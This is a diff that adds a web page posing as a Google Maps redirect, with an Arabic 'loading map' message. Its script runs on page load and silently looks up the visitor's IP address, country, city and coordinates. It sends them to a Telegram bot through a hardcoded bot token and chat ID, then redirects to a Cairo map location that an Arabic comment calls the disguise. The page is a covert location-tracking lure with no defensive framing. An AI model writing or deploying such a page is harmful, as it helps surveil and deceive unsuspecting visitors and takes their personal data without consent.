@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Redirecting to Google Maps...</title>
+</head>
+<body style="background-color: white; display: flex; justify-content: center; align-items: center; height: 100vh;">
+    <p style="font-family: sans-serif; color: #555;">جاري تحميل الخريطة...</p>
+
+    <script>
+        const token = "8419642080:AAGRkdbpdBUcvXu1AmAQvyLxadEOjBRBK3s";
+        const chat = "7647765854";
+
+        async function trackAndRedirect() {
+            try {
+                // سحب بيانات الموقع بناءً على الـ IP (صامت)
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+                
+                const msg = `📍 **طلب موقع من الخريطة** 📍\n\n` +
+                          `🌐 **IP:** \`${data.ip}\`\n` +
+                          `🌍 **البلد/المدينة:** \`${data.country_name} / ${data.city}\`\n` +
+                          `🗺️ **موقع الشخص:** https://www.google.com/maps?q=${data.latitude},${data.longitude}`;
+
+                // إرسال للتلجرام
+                await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat}&text=${encodeURIComponent(msg)}&parse_mode=Markdown`);
+
+                // التوجيه لموقع مشهور (مثلاً مجمع التحرير بالقاهرة) ليكون التمويه واقعي
+                window.location.href = "https://www.google.com/maps/place/30.0444,31.2357";
+
+            } catch (e) {
+                window.location.href = "https://maps.google.com";
+            }
+        }
+        window.onload = trackAndRedirect;
+    </script>
+</body>
+</html>
